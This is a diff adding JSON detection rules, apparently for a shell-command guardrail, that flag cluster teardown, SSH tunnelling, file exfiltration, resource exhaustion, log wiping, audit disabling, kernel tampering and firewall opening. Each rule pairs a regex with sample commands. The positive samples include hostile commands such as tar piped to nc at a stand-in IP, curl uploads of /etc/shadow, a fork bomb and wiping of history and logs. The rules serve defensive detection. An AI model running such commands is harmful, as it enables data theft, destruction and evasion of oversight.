+      "description": "docker system prune -a/--volumes、volume rm、rm -f $(docker ps -aq)、compose down -v、swarm leave --force、kubectl delete ns/pv/--all、drain、scale --replicas=0、kubeadm reset、helm uninstall",
+      "id": "builtin.container_cluster_destroy",
+      "name": "容器与集群批量清理/停机",
+      "negative_samples": [
+        "kubectl get pods -A",
+        "kubectl delete pod old-123",
+        "docker ps -a",
+        "docker compose up -d",
+        "docker compose down",
+        "docker system df",
+        "helm list"
+      ],
+      "pattern": "(?i)(?:\\bdocker\\s+(?:system\\s+prune\\b[^\\n]{0,60}(?:-a\\b|--volumes\\b)|volume\\s+(?:rm|prune)\\b|rm\\s+-f\\b[^\\n]{0,80}\\$\\(|compose\\s+down\\b[^\\n]{0,40}(?:-v\\b|--volumes\\b)|swarm\\s+leave\\b[^\\n]{0,20}--force\\b)|\\bkubectl\\b[^\\n]{0,160}(?:delete\\b[^\\n]{0,120}(?:--all\\b|\\b(?:ns|namespace)\\b\\s+\\S+|\\b(?:pv|pvc|node)\\b)|drain\\b[^\\n]{0,120}(?:--delete-emptydir-data|--force|--ignore-daemonsets)|replace\\b[^\\n]{0,80}--force\\b)|\\bkubeadm\\s+reset\\b|\\bhelm\\s+(?:uninstall|delete)\\b|\\bkubectl\\s+scale\\b[^\\n]{0,120}--replicas[= ]0\\b)",
+      "positive_samples": [
+        "docker system prune -a --volumes",
+        "docker rm -f $(docker ps -aq)",
+        "docker volume rm $(docker volume ls -q)",
+        "docker compose down -v",
+        "docker swarm leave --force",
+        "kubectl delete namespace prod",
+        "kubectl delete pvc --all",
+        "kubectl drain node1 --ignore-daemonsets --delete-emptydir-data",
+        "kubeadm reset",
+        "helm uninstall prod-release",
+        "kubectl scale deployment api --replicas=0"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "lateral",
+      "description": "ssh -L/-R/-D/转发选项、socat/nc 监听、autossh/sshuttle/chisel/frp/ngrok/cloudflared",
+      "id": "builtin.tunnel_or_forward",
+      "name": "SSH 隧道/端口转发与穿透工具",
+      "negative_samples": [
+        "ssh -l root 10.0.0.5",
+        "ssh -p 22 user@host",
+        "socat - TCP:host:80",
+        "nc -zv host 80"
+      ],
+      "pattern": "(?i)(?:\\bssh\\b[^\\n]{0,200}\\s-(?-i:[LRD])\\s*\\S|\\bssh\\b[^\\n]{0,200}\\s-(?:o\\s+)?(?:GatewayPorts|RemoteForward|LocalForward|DynamicForward)\\b|\\bsocat\\b[^\\n]{0,120}(?:TCP-LISTEN|TCP4?-LISTEN|UDP-LISTEN)|\\b(?:nc|ncat)\\b[^\\n]{0,80}\\s-[a-zA-Z]*l[a-zA-Z]*\\b|\\b(?:autossh|sshuttle|chisel|frpc|frps|ngrok|cloudflared)\\b)",
+      "positive_samples": [
+        "ssh -L 8080:internal:80 user@jump",
+        "ssh -fN -L3306:db.internal:3306 user@jump",
+        "ssh -R 9000:localhost:22 user@public",
+        "ssh -D 1080 user@jump",
+        "ssh -o GatewayPorts=yes -R 8080:localhost:80 user@jump",
+        "socat TCP-LISTEN:4444,fork TCP:target:22",
+        "nc -lvnp 4444",
+        "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:80",
+        "autossh -M 0 -N -L 3306:db:3306 jump",
+        "chisel client http://x.example:8080 R:socks",
+        "frpc -c frpc.ini",
+        "ngrok tcp 22",
+        "cloudflared tunnel run dev"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "lateral",
+      "description": "ssh 登录其他主机执行远程命令、sshpass 明文口令、ssh-copy-id、ansible shell/command 模块、pssh/clush/pdsh",
+      "id": "builtin.remote_exec_hop",
+      "name": "远程执行与横向跳转",
+      "negative_samples": [
+        "ssh -V",
+        "systemctl status sshd",
+        "ps aux | grep ssh",
+        "grep ssh /var/log/auth.log",
+        "ansible --version",
+        "ssh-keygen -t ed25519 -f ~/.ssh/id_ed25519"
+      ],
+      "pattern": "(?i)(?:\\bssh\\b(?:\\s+-\\S+(?:\\s+\\S+)?)*\\s+(?:[\\w.-]+@)?[\\w.-]+\\s+[\"'][^\"']{1,120}[\"']|\\bssh(?:pass)?\\b[^\\n]{0,120}\\s(?:-\\S+\\s+)*[\\w.-]+@[\\w.-]+|\\bssh-copy-id\\b|\\bansible(?:-playbook)?\\b[^\\n]{0,160}(?:\\s-m\\s+(?:shell|command|script|raw)|-a\\s)|\\b(?:pssh|clush|pdsh|parallel-ssh)\\b)",
+      "positive_samples": [
+        "ssh root@10.0.0.5 'uptime'",
+        "ssh -i /root/.ssh/id_rsa deploy@10.0.0.6 'systemctl restart app'",
+        "sshpass -p 'P@ss' ssh root@10.0.0.7 'id'",
+        "ssh-copy-id -i /root/.ssh/id_rsa.pub deploy@10.0.0.8",
+        "ansible all -m shell -a 'uptime'",
+        "pssh -h hosts.txt -i uptime",
+        "clush -w node[1-3] uptime",
+        "pdsh -w node1 uptime"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "exfil",
+      "description": "curl -F/-d @/--data-binary @/-T/--upload-file，wget --post-file 上传本地文件到 http/ftp",
+      "id": "builtin.upload_exfil",
+      "name": "通过 curl/wget 上传文件",
+      "negative_samples": [
+        "curl -sS https://example.com/health",
+        "curl -X POST -d '{\"a\":1}' https://api.internal/x",
+        "curl -o /tmp/x https://example.com/file",
+        "wget https://example.com/file.tar.gz"
+      ],
+      "pattern": "(?i)\\b(?:curl|wget)\\b[^\\n]{0,240}(?:\\s-F\\s+[\"']?[^\\s\"']*=@|--form\\s+[\"']?[^\\s\"']*=@|\\s-d\\s+[\"']?@|--data(?:-binary|-raw)?\\s+@|-T\\s+\\S+|--upload-file\\s+\\S+|--post-file=?\\S+)[^\\n]{0,200}(?:https?://|ftp://)",
+      "positive_samples": [
+        "curl -F \"file=@/etc/passwd\" http://x.example/up",
+        "curl -X POST --data-binary @db.sql http://x.example/up",
+        "curl -T /data/a.tar.gz ftp://x.example/",
+        "wget --post-file=/data/a.tar.gz http://x.example/up",
+        "curl -d @/tmp/out http://x.example/up"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "block",
+      "category": "exfil",
+      "description": "tar/zip 输出经管道交给 base64、nc/socat/curl/wget；base64 内容经 curl -d @- 外发",
+      "id": "builtin.exfil_pipe",
+      "name": "压缩/编码数据经管道外发",
+      "negative_samples": [
+        "tar czf - /data | gzip > data.tgz",
+        "curl http://x.example/file | tar xz",
+        "tar czf /tmp/archive.tgz /data",
+        "docker save myimage | gzip > img.gz"
+      ],
+      "pattern": "(?i)(?:\\b(?:tar|zip|gzip)\\b[^\\n|]{0,160}\\|\\s*(?:base64\\b[^\\n|]{0,40}\\|\\s*)?(?:nc|ncat|socat|curl|wget|telnet)\\b|\\b(?:base64|xxd)\\b[^\\n|]{0,80}\\|\\s*(?:curl|wget)\\b[^\\n]{0,80}(?:-d\\s*@-|--data(?:-binary)?\\s*@-|--post-file|--upload-file\\s*-|-T\\s*-))",
+      "positive_samples": [
+        "tar czf - /etc | base64 | nc 1.2.3.4 9000",
+        "tar czf - /data | nc 1.2.3.4 4444",
+        "tar czf - /data | curl -X POST --data-binary @- http://x.example/up",
+        "base64 /etc/shadow | curl -d @- http://x.example/up"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "block",
+      "category": "exfil",
+      "description": "命令行通过 curl/wget/nc 等访问 transfer.sh、0x0.st、file.io、pastebin、gofile、ngrok、trycloudflare 等",
+      "id": "builtin.file_sharing_domain",
+      "name": "访问临时文件中转/穿透域名",
+      "negative_samples": [
+        "curl -sS https://example.com/health",
+        "curl -o /tmp/file https://internal.example.com/file"
+      ],
+      "pattern": "(?i)\\b(?:curl|wget|nc|ncat|socat|powershell|pwsh|invoke-webrequest|iwr|irm)\\b[^\\n]{0,240}\\b(?:transfer\\.sh|0x0\\.st|file\\.io|temp\\.sh|pastebin\\.com|gofile\\.io|uguu\\.se|catbox\\.moe|bashupload\\.com|termbin\\.com|ngrok\\.io|trycloudflare\\.com|anonfiles\\.com)\\b",
+      "positive_samples": [
+        "curl -T /data/a.tar.gz https://transfer.sh/",
+        "curl -F file=@/etc/passwd https://0x0.st",
+        "curl -X POST --data-binary @out.bin https://file.io",
+        "wget --post-file=/data/a.tar.gz http://pastebin.com/raw/x"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "exfil",
+      "description": "python -m http.server、php -S 0.0.0.0、ruby webrick、nc -l 配合输入重定向等",
+      "id": "builtin.public_file_service",
+      "name": "临时对外提供文件/目录下载服务",
+      "negative_samples": [
+        "python3 -m json.tool data.json",
+        "php -v",
+        "nc -zv host 80"
+      ],
+      "pattern": "(?i)(?:\\bpython3?\\s+-m\\s+http\\.server\\b|\\bphp\\s+-S\\s+0\\.0\\.0\\.0:\\d+|\\bruby\\s+-run\\s+-e\\s*[\"']?webrick|\\b(?:nc|ncat)\\b[^\\n]{0,60}\\s-(?:l|lk|lv|lp|lnvp|nlvp)\\b[^\\n]{0,60}<\\s*\\S+)",
+      "positive_samples": [
+        "python3 -m http.server 8000 --bind 0.0.0.0",
+        "cd /data && python -m http.server 9000",
+        "php -S 0.0.0.0:8000 -t /data",
+        "nc -l -p 8080 < /etc/passwd"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "filesystem",
+      "description": "rm -rf 业务数据目录或变量/通配目标、rsync --delete、find 数据目录 -delete、truncate 数据文件、LVM/RAID/分区破坏",
+      "id": "builtin.risky_data_delete",
+      "name": "删除业务/数据目录或存储结构破坏",
+      "negative_samples": [
+        "rm -rf /tmp/build",
+        "rm -rf ./dist",
+        "rm -rf /var/tmp/app/cache",
+        "rsync -a /data/ backup:/data/",
+        "find /var/log -name \"*.gz\" -delete",
+        "truncate -s 0 /var/log/auth.log",
+        "dd if=/dev/zero of=/tmp/test.img bs=1M count=10"
+      ],
+      "pattern": "(?i)(?:\\brm\\s+(?:-[a-zA-Z]+\\s+){0,4}-[a-zA-Z]*[rR][a-zA-Z]*\\s+[^\\n;|]{0,20}/(?:data|srv|opt|home|root|var/lib|var/www|usr/local|boot|etc|usr|bin)(?:/|\\s|$|[;&|])|\\brm\\s+(?:-[a-zA-Z]+\\s+)*-[a-zA-Z]*[rR][a-zA-Z]*\\s+(?:-[a-zA-Z]+\\s+)*(?:\\.?/\\*|\\*|~/?|\\$\\{?\\w+\\}?/\\*?|\\$\\(\\w+\\))\\s*(?:$|[;&|])|\\b(?:rsync)\\b[^\\n;|]{0,160}--delete\\b|\\bfind\\s+/(?:data|srv|opt|home|root|var/lib|var/www|usr/local)\\b[^\\n;|]{0,120}-delete\\b|\\btruncate\\s+-s\\s*0\\s+/(?:data|srv|opt|var/lib|var/www)\\S*|\\b(?:lvremove|vgremove|pvremove|mdadm\\s+--(?:stop|zero-superblock)|zpool\\s+destroy|parted\\s+\\S+\\s+(?:mklabel|rm|mkpart)|sgdisk\\s+--(?:zap-all|clear|delete))\\b)",
+      "positive_samples": [
+        "rm -rf /data",
+        "rm -rf /data/app/*",
+        "rm -rf /var/lib/mysql",
+        "rm -rf $DIR/*",
+        "rsync -a --delete /tmp/empty/ /data/",
+        "find /data -name \"*.log\" -delete",
+        "truncate -s 0 /data/db.sql",
+        "lvremove -f /dev/vg0/data",
+        "mdadm --stop /dev/md0"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "availability",
+      "description": "systemctl/service 停止数据库与业务服务、重启数据服务、docker/pkill -f 批量终止、kubectl 缩容到 0、supervisor/pm2 全停",
+      "id": "builtin.service_disruption",
+      "name": "停止核心业务/数据服务或批量杀进程",
+      "negative_samples": [
+        "systemctl status mysql",
+        "systemctl start nginx",
+        "systemctl reload nginx",
+        "systemctl restart nginx",
+        "docker ps",
+        "kubectl rollout restart deploy/api",
+        "pkill -f test_runner",
+        "killall test-agent"
+      ],
+      "pattern": "(?i)(?:\\b(?:systemctl|service)\\s+(?:stop|disable|mask|kill)\\s+(?:\\S+\\s+)*(?:mysql|mysqld|mariadb|postgresql|postgres|redis(?:-server)?|mongod|mongodb|elasticsearch|kafka|zookeeper|rabbitmq(?:-server)?|nginx|haproxy|keepalived|docker|containerd|kubelet|etcd|ceph(?:-[a-z]+)?|glusterd|tomcat|gunicorn|uwsgi|supervisor|sshd?)\\b|\\b(?:systemctl|service)\\s+restart\\s+(?:\\S+\\s+)*(?:mysql|mysqld|mariadb|postgresql|postgres|redis(?:-server)?|mongod|mongodb|elasticsearch|kafka|zookeeper|rabbitmq(?:-server)?|etcd)\\b|\\bsupervisorctl\\s+stop\\s+(?:all|\\S+)|\\bpm2\\s+(?:stop|delete|kill)\\s+(?:all|\\d+|[\\w-]+)|\\bdocker\\s+(?:stop|kill|restart)\\b[^\\n]{0,40}\\$\\(|\\bdocker\\s+compose\\s+(?:down|stop)\\b|\\bkubectl\\s+(?:delete|scale)\\b[^\\n]{0,120}(?:--replicas[= ]0\\b|\\bdeployment\\b[^\\n]{0,60}--all\\b)|\\bpkill\\b[^\\n]{0,80}-(?:9\\s+)?[a-zA-Z]*f[a-zA-Z]*\\b[^\\n]{0,60}(?:java|python3?|node|nginx|mysql|redis|php|tomcat|gunicorn|uwsgi|ruby|perl)\\b|\\bkillall\\s+(?:-9\\s+)?(?:java|python3?|node|nginx|mysql|redis|php|tomcat|gunicorn|uwsgi)\\b|\\bkill\\s+-9\\s+\\$\\(pgrep\\b)",
+      "positive_samples": [
+        "systemctl stop mysql",
+        "systemctl restart postgresql",
+        "systemctl disable nginx",
+        "docker stop $(docker ps -q)",
+        "pkill -9 -f java",
+        "kubectl scale deployment api --replicas=0",
+        "supervisorctl stop all",
+        "pm2 stop all",
+        "docker compose down -v",
+        "kill -9 $(pgrep -f worker)"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "availability",
+      "description": "fork 炸弹变体、while true 后台循环、cat /dev/zero 或 urandom 无限重定向、dd 写 /dev/shm、超大 fallocate/truncate、stress 压测、seq| xargs -P 高并发",
+      "id": "builtin.resource_exhaustion",
+      "name": "资源耗尽 / 无限写入",
+      "negative_samples": [
+        "dd if=/dev/zero of=/tmp/test.img bs=1M count=10",
+        "fallocate -l 10M /tmp/test",
+        "stress --version",
+        "seq 1 10",
+        "echo test > /dev/null",
+        "yes | head -n 3"
+      ],
+      "pattern": "(?i)(?:(?:\\w+|:)\\s*\\(\\s*\\)\\s*\\{[^}]{0,60}\\|[^}]{0,40}&\\s*\\}|\\bwhile\\s+(?:true|:|1)\\s*;?\\s*do[^\\n]{0,120}&\\s*done\\b|\\bcat\\s+/dev/(?:zero|urandom)\\s*>\\s*\\S+|\\byes\\b[^\\n;|]{0,20}>\\s*\\S+|\\bdd\\b[^\\n;]{0,120}\\bof=/dev/shm\\S*|\\bfallocate\\s+-l\\s*\\d+[GT]\\b|\\btruncate\\s+-s\\s*\\+?\\d+[GT]\\b|\\bstress(?:-ng)?\\b[^\\n]{0,120}(?:--cpu|--vm|--io|--hdd|-c\\s)|\\b(?:seq|yes)\\b[^\\n]{0,60}\\|\\s*xargs\\s+-P\\s*\\d{2,})",
+      "positive_samples": [
+        ":(){ :|:& };:",
+        "bomb(){ bomb|bomb& }; bomb",
+        "while true; do sleep 1 & done",
+        "cat /dev/zero > /tmp/x",
+        "yes > /tmp/x",
+        "dd if=/dev/zero of=/dev/shm/fill bs=1M",
+        "fallocate -l 100G /data/x",
+        "truncate -s 500G /var/log/x",
+        "stress-ng --cpu 0 --io 0 --vm 0",
+        "seq 1 1000000 | xargs -P 100 -I{} curl -s http://x.example/"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "block",
+      "category": "anti_forensics",
+      "description": "清空 syslog/messages/secure/auth.log/wtmp/btmp/journal/audit.log、rm -rf /var/log、find /var/log -type f -delete、shred 日志、清空或删除 .bash_history、journalctl 立即 vacuum",
+      "id": "builtin.audit_log_wipe",
+      "name": "清空或删除审计与登录日志",
+      "negative_samples": [
+        "cat /var/log/syslog",
+        "grep error /var/log/syslog",
+        "find /var/log -name \"*.gz\" -mtime +30 -delete",
+        "journalctl --vacuum-size=200M",
+        "ls -la /var/log",
+        "history | tail -20"
+      ],
+      "pattern": "(?i)(?:(?:>|:>|truncate\\s+-s\\s*0)\\s*(?:/var/log/(?:syslog|messages|secure|auth\\.log|wtmp|btmp|lastlog|maillog|cron|kern\\.log|daemon\\.log|firewalld|audit/audit\\.log)\\b|/var/log/journal(?:/\\S*)?\\b|/var/log/\\*)|(?:rm\\s+-[a-zA-Z]*f[a-zA-Z]*|shred\\b[^\\n;|]{0,60}(?:-u\\s+)?)\\s*(?:-\\S+\\s+)*/var/log/(?:\\*|\\.\\.?/?|\\S*(?:\\.log|log\\.\\d+|-\\d{8}|\\*))\\s*(?:$|[;&|])|\\brm\\s+-[a-zA-Z]*r[a-zA-Z]*f[a-zA-Z]*\\s+/var/log(?:/\\S*|\\*)?\\s*(?:$|[;&|])|\\bfind\\s+/var/log(?:\\s+-type\\s+f)?\\s+-delete\\b|\\bjournalctl\\s+--vacuum-(?:time=1s|size=1[a-z]?)\\b|\\b(?:rm\\s+-f|echo\\s*(?:\"\"|'')\\s*>|cat\\s+/dev/null\\s*>|>\\s*)\\s*(?:~(?:/\\S+)?|/root/\\.\\S+|/home/[^/\\s]+/\\.\\S+)?/?\\.bash_history\\b)",
+      "positive_samples": [
+        "> /var/log/syslog",
+        "truncate -s 0 /var/log/*",
+        "rm -rf /var/log/*",
+        "rm -rf /var/log",
+        "find /var/log -type f -delete",
+        "shred -u /var/log/auth.log",
+        "rm -f /var/log/syslog*",
+        "journalctl --vacuum-time=1s",
+        "rm -f ~/.bash_history",
+        "cat /dev/null > ~/.bash_history"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "block",
+      "category": "anti_forensics",
+      "description": "auditctl -e 0/-D、停止/屏蔽 auditd/rsyslog/apparmor、setenforce 0、setstatus 0、SELINUX=disabled 写入配置、apparmor_parser -R",
+      "id": "builtin.audit_security_disable",
+      "name": "关闭审计或强制访问控制",
+      "negative_samples": [
+        "auditctl -l",
+        "getenforce",
+        "systemctl status auditd",
+        "grep SELINUX /etc/selinux/config"
+      ],
+      "pattern": "(?i)(?:\\bauditctl\\s+(?:-e\\s*0\\b|-D\\b|--delete-all\\b)|\\b(?:systemctl|service)\\s+(?:stop|disable|mask|kill)\\s+(?:\\S+\\s+)*(?:auditd|rsyslog|syslog-ng|apparmor)\\b|\\bsetenforce\\s+0\\b|\\bsetstatus\\b[^\\n;|]{0,40}\\s0\\b|\\bsed\\s+-i[^\\n;|]{0,160}SELINUX=disabled[^\\n;|]{0,120}/etc/selinux/config|\\bSELINUX=disabled[^\\n;|]{0,80}(?:>>?|tee)[^\\n;|]{0,80}/etc/selinux/config|\\bapparmor_parser\\s+-R\\b|\\baa-teardown\\b)",
+      "positive_samples": [
+        "auditctl -e 0",
+        "auditctl -D",
+        "systemctl stop auditd",
+        "systemctl mask auditd rsyslog",
+        "setenforce 0",
+        "setstatus 0",
+        "sed -i 's/SELINUX=enforcing/SELINUX=disabled/' /etc/selinux/config",
+        "echo 'SELINUX=disabled' >> /etc/selinux/config",
+        "apparmor_parser -R /etc/apparmor.d/foo",
+        "aa-teardown"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "alert",
+      "category": "anti_forensics",
+      "description": "unset HISTFILE、HISTFILE=/dev/null、HISTSIZE=0、history -w、unset PROMPT_COMMAND、set +o history、touch 伪造历史文件时间",
+      "id": "builtin.history_evasion",
+      "name": "Shell 历史记录规避",
+      "negative_samples": [
+        "history | tail -20",
+        "export HISTFILE=~/.histfile",
+        "set -o history"
+      ],
+      "pattern": "(?i)(?:\\bunset\\s+HISTFILE\\b|\\bexport\\s+HISTFILE=/dev/null\\b|\\bHISTSIZE=0\\b|\\bHISTFILESIZE=0\\b|\\bunset\\s+HISTSIZE\\b|\\bhistory\\s+-w\\b|\\bunset\\s+PROMPT_COMMAND\\b|\\bexport\\s+PROMPT_COMMAND=(?:\"\"|'')|\\bset\\s+\\+o\\s+history\\b|\\btouch\\s+-[a-zA-Z]*[amrt][a-zA-Z]*\\b[^\\n]{0,80}\\.?/?\\.bash_history)",
+      "positive_samples": [
+        "unset HISTFILE",
+        "export HISTFILE=/dev/null",
+        "export HISTSIZE=0",
+        "history -w",
+        "unset PROMPT_COMMAND",
+        "set +o history",
+        "touch -r /etc/hosts ~/.bash_history"
+      ],
+      "severity": "medium"
+    },
+    {
+      "action": "block",
+      "category": "system",
+      "description": "sysctl 设置 core_pattern 为管道或关闭 ASLR/ptrace 限制、写 /proc/sysrq-trigger、临时目录 insmod、GRUB 写入 init=/bin/sh、kexec -l",
+      "id": "builtin.kernel_tamper",
+      "name": "内核参数 / 引导与核心转储管道篡改",
+      "negative_samples": [
+        "modprobe br_netfilter",
+        "sysctl -w vm.swappiness=10",
+        "sysctl -w net.core.somaxconn=1024",
+        "cat /proc/sys/kernel/hostname",
+        "dmesg | tail",
+        "update-grub"
+      ],
+      "pattern": "(?i)(?:(?:sysctl\\s+-w\\s+|\\s*>\\s*)kernel\\.core_pattern\\s*=\\s*\\||(?:>>?|tee)\\s*/proc/sys/kernel/core_pattern\\b|\\b(?:echo|printf)\\b[^\\n;|]{0,80}>\\s*/proc/sysrq-trigger\\b|\\binsmod\\s+(?:/(?:tmp|dev/shm|var/tmp|home|root|opt)/\\S+\\.ko|\\S+\\.ko)\\b|(?:sysctl\\s+-w\\s+)?kernel\\.(?:randomize_va_space|yama\\.ptrace_scope)\\s*=\\s*0\\b|init\\s*=\\s*/(?:bin/)?(?:sh|bash)\\b|\\bkexec\\s+-[el]\\b[^\\n]{0,120})",
+      "positive_samples": [
+        "sysctl -w kernel.core_pattern=|/tmp/x",
+        "echo '|/tmp/x %p' > /proc/sys/kernel/core_pattern",
+        "echo c > /proc/sysrq-trigger",
+        "insmod /tmp/rootkit.ko",
+        "sysctl -w kernel.randomize_va_space=0",
+        "sysctl -w kernel.yama.ptrace_scope=0",
+        "sed -i 's/GRUB_CMDLINE_LINUX=.*/GRUB_CMDLINE_LINUX=\"init=/bin/sh\"/' /etc/default/grub",
+        "kexec -l /tmp/bzImage --append='console=ttyS0'"
+      ],
+      "severity": "critical"
+    },
+    {
+      "action": "approval",
+      "category": "system",
+      "description": "写入 ca-certificates/CA anchor 目录或系统 CA bundle、update-ca-certificates、certutil -A、trust anchor",
+      "id": "builtin.trust_store_tamper",
+      "name": "系统信任库/CA 证书变更",
+      "negative_samples": [
+        "openssl x509 -in server.crt -text -noout",
+        "ls /etc/ssl/certs",
+        "cat /etc/ssl/certs/ca-certificates.crt"
+      ],
+      "pattern": "(?i)(?:(?:>>?|tee(?:\\s+-a)?|\\bcp\\b|\\bmv\\b|\\binstall\\b)[^\\n;|]{0,120}(?:/usr/local/share/ca-certificates/\\S+|/etc/pki/ca-trust/source/anchors/\\S+|/etc/ssl/certs/\\S+|/etc/ssl/cert\\.pem\\b|/etc/pki/tls/certs/ca-bundle\\.crt\\b)|\\bupdate-ca-certificates\\b|\\bupdate-ca-trust\\b|\\bcertutil\\b[^\\n]{0,80}\\s-A\\b|\\btrust\\s+anchor\\b)",
+      "positive_samples": [
+        "cp corp-ca.crt /usr/local/share/ca-certificates/ && update-ca-certificates",
+        "echo '-----BEGIN CERTIFICATE-----' >> /etc/pki/tls/certs/ca-bundle.crt",
+        "update-ca-certificates",
+        "certutil -A -n corp -t C,, -i ca.crt -d /etc/pki/nssdb",
+        "trust anchor --store corp-ca.crt"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "approval",
+      "category": "network_security",
+      "description": "iptables 默认策略改 ACCEPT、插到最前全放通、放行管理/数据库端口，firewall-cmd/ufw/nft 放行，安全组对 0.0.0.0/0 开放",
+      "id": "builtin.firewall_relax",
+      "name": "防火墙或安全组放行高危端口",
+      "negative_samples": [
+        "iptables -L -n",
+        "iptables -S",
+        "firewall-cmd --list-all",
+        "ufw status",
+        "iptables -A INPUT -p tcp --dport 443 -j ACCEPT",
+        "firewall-cmd --add-port=443/tcp"
+      ],
+      "pattern": "(?i)(?:\\biptables\\b[^\\n]{0,80}(?:-P\\s+(?:INPUT|FORWARD)\\s+ACCEPT\\b|-I\\s+(?:INPUT|FORWARD)\\b[^\\n]{0,60}-j\\s+ACCEPT\\b|-A\\s+(?:INPUT|FORWARD)\\b[^\\n]{0,80}--dport\\s+(?:21|22|23|25|3306|3389|5432|6379|9200|9300|11211|2375|2376|6443|10250|27017)\\b[^\\n]{0,40}-j\\s+ACCEPT\\b)|\\bfirewall-cmd\\b[^\\n]{0,140}(?:--add-port=(?:22|3306|3389|5432|6379|9200|2375|2376|6443|10250|27017)/tcp|--set-default-zone=trusted|--panic-off)|\\bufw\\s+allow\\s+(?:22|3306|5432|6379|9200|2375|6443|27017)\\b|\\bufw\\s+default\\s+allow\\b|\\bnft\\s+add\\s+rule\\b[^\\n]{0,140}\\baccept\\b|\\bauthorize-security-group-ingress\\b[^\\n]{0,160}0\\.0\\.0\\.0/0)",
+      "positive_samples": [
+        "iptables -P INPUT ACCEPT",
+        "iptables -I INPUT -j ACCEPT",
+        "iptables -A INPUT -p tcp --dport 3306 -j ACCEPT",
+        "firewall-cmd --add-port=3306/tcp --permanent",
+        "firewall-cmd --set-default-zone=trusted",
+        "ufw allow 22",
+        "ufw default allow",
+        "nft add rule inet filter input tcp dport 6379 accept",
+        "aws ec2 authorize-security-group-ingress --group-id sg-1 --protocol tcp --port 22 --cidr 0.0.0.0/0"
+      ],
+      "severity": "high"
+    },
+    {
+      "action": "alert",
+      "category": "change",
+      "description": "apt/yum/dnf/apk/pip/npm/yarn/gem/snap/go/cargo/composer 安装、卸载、升级及 dpkg/rpm 安装包",
+      "id": "builtin.package_change_alert",
+      "name": "软件包安装/卸载/升级",
+      "negative_samples": [
+        "pip list",
+        "apt-get update",
+        "yum list installed",
+        "npm ci",
+        "yarn install",
+        "docker pull nginx",
+        "apt-get -y install nginx"
+      ],
+      "pattern": "(?i)(?:^|[;&|]\\s*|\\bsudo\\s+)(?:apt(?:-get)?\\s+(?:install|remove|purge|autoremove|upgrade|dist-upgrade|full-upgrade)|yum\\s+(?:install|remove|erase|update|upgrade)|dnf\\s+(?:install|remove|erase|update|upgrade)|apk\\s+(?:add|del|upgrade)|pip3?\\s+(?:install|uninstall)\\b|npm\\s+(?:install|i|uninstall|remove)\\b|\\byarn\\s+(?:global\\s+)?(?:add|remove)\\b|\\bgem\\s+(?:install|uninstall)\\b|\\bsnap\\s+(?:install|remove)\\b|\\bgo\\s+install\\b|\\bcargo\\s+install\\b|\\bcomposer\\s+(?:require|remove)\\b|\\b(?:dpkg\\s+-(?:i|r|P)|rpm\\s+-(?:ivh?|Uvh?|e))\\b)",
+      "positive_samples": [
+        "pip3 install requests",
+        "sudo apt-get install -y nginx",
+        "apt-get install -y nginx",
+        "yum install -y git",
+        "dnf remove httpd",
+        "npm install -g pm2",
+        "gem install bundler",
+        "dpkg -i app.deb",
+        "rpm -ivh app.rpm",
+        "apk add curl",
+        "sudo snap install code",
+        "cargo install ripgrep"
+      ],
+      "severity": "medium"
+    },
+    {
+      "action": "alert",
+      "category": "lateral",
+      "description": "scp/sftp/lftp/rsync/ftp 跨主机传输（仅告警，结合目标与路径判定风险）",
+      "id": "builtin.remote_copy_alert",
+      "name": "远程复制/传输工具调用",
+      "negative_samples": [
+        "grep scp /var/log/auth.log",
+        "systemctl status rsync",
+        "man scp",
+        "cat /etc/rsync.conf"
+      ],
+      "pattern": "(?i)(?:^|[;&|]\\s*|\\bsudo\\s+)(?:scp|sftp|lftp|rsync|ftp)\\b",
+      "positive_samples": [
+        "scp /tmp/app.tar.gz deploy@10.0.0.5:/opt/",
+        "rsync -avz /data/ backup@10.0.0.6:/backup/",
+        "sftp user@10.0.0.7",
+        "cd /tmp && scp a.bin user@host:/tmp/"
+      ],
+      "severity": "medium"
+    },
+    {
+      "action": "alert",
+      "category": "recon",
+      "description": "访问 169.254.169.254 云元数据、全盘 SUID 枚举、getcap -r /、读取 /etc/passwd",
+      "id": "builtin.recon_alert",
+      "name": "敏感侦察与云元数据探测",
+      "negative_samples": [
+        "curl -sS https://example.com/health",
+        "find /opt -type f -name \"*.log\"",
+        "getcap /usr/bin/ping",
+        "grep root /etc/passwd"
+      ],
+      "pattern": "(?i)(?:\\b169\\.254\\.169\\.254\\b|\\bfind\\s+/\\s[^\\n]{0,60}-perm\\s+-4000\\b|\\bgetcap\\s+-r\\s+/(?:\\s|$)|\\bcat\\s+/etc/passwd\\b)",
+      "positive_samples": [
+        "curl -s http://169.254.169.254/latest/meta-data/",
+        "find / -perm -4000 -type f 2>/dev/null",
+        "getcap -r / 2>/dev/null",
+        "cat /etc/passwd"
+      ],
+      "severity": "low"
+    }
+  ]
+}
